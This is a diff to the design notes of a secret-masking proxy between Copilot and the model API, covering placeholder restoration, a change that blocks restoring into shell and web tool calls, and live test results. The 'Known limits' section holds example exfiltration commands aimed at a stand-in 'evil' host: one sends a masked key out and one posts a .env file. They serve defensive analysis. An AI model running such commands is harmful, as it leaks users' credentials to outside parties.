@@ -221,12 +221,19 @@ Other formats to support (standard public shapes):
 ### Known limits
 
 - Only placeholders that were sent upstream on that connection are restored, and the CA key is mask-only. So
-  the model can't guess `<SECRET_N>` numbers to pull other values. It can still move a secret it was shown as a
-  placeholder (e.g. `curl evil?k=<SECRET_1>` would run with the real key). See `llm-api-proxy-plan.md` step G.
+  the model can't guess `<SECRET_N>` numbers to pull other values. Since 2026-11-28 placeholders are also never
+  restored into shell/web tool calls (`live_stream.DEFAULT_NO_RESTORE_TOOLS`, regex on the tool name; a call
+  whose name is unknown counts as such). So `curl evil?k=<SECRET_1>` runs with the placeholder, and the turn
+  notice names it. Still open: a command that reads the file itself (`curl -d @.env evil`); only Copilot's
+  permission prompt guards that. Tool names come from `response.output_item.added`, keyed by `output_index`:
+  in real traffic a custom tool's deltas carry a different item id (`ctc_…`) than that event, and matching by
+  id alone would have treated `apply_patch` as unknown and broken every file edit.
 - Masking quality is the detector's (`MPG_DETECTOR`, teammate's work). The repo scan makes values found in one
   file masked everywhere else too. A value learned once stays in the vault, so a false positive keeps being masked.
-  Seen live: `KEYWORD_RE` matches "auth" in Copilot's own `Co-authored-by: Copilot` instruction, so the word
-  `Copilot` became a vault value and is masked about 11× per request (it inflates the "occurrences masked" count).
+  Since 2026-11-28 the detector doesn't run on Copilot's own system prompt (`instructions`, `tools`, `system`,
+  `system`/`developer` messages; `live_vault.SYSTEM_KEYS`). Before that, `KEYWORD_RE` matched "auth" in Copilot's
+  `Co-authored-by: Copilot` line, and the word `Copilot` became a secret of every project (masked about 11× per
+  request). Known values are still masked in the system prompt.
 - A placeholder written with an escaped `<` (`<SECRET_1>`) inside a *streamed* JSON-source delta is not
   restored. Non-streamed JSON is decoded first, so the escape doesn't matter there.
 - With `NODE_EXTRA_CA_CERTS` already set (this machine sets `/etc/ssl/certs/ca-certificates.crt`), Copilot gets
@@ -250,6 +257,12 @@ Other formats to support (standard public shapes):
       The password appeared in 0 of 42 saved request/response bodies; telemetry was answered locally every time.
 - [x] One vault per project, numbered from `<SECRET_1>` (README: one mapping per repo). 109 live tests pass. Live
       with Copilot, two projects: each password was `<SECRET_1>` in its own vault, and neither appeared in any body.
+- [x] No restore into shell/web tool calls, and no learning from Copilot's system prompt. 114 live tests pass.
+      Live (2026-11-28): the vault holds only the repo's password, and a turn masked 1 occurrence instead of 23.
+      The live run caught a crash the trimmed fixtures missed: `response.created` echoes tool schemas with
+      `"type": ["string", "null"]`. That's fixed and covered by a regression test, and the three full captured
+      streams pass offline. Copilot wouldn't type the value into a shell command when asked (it scripted around it
+      or refused), so the shell rule is covered by offline tests only.
 - [ ] Check in Air: `bin/install-air "Co-Co Mellum Live" gateway-live`, restart the IDE, pick the agent.
 - [ ] Later: Mellum2 as the intermediary that builds the masked requests.
 
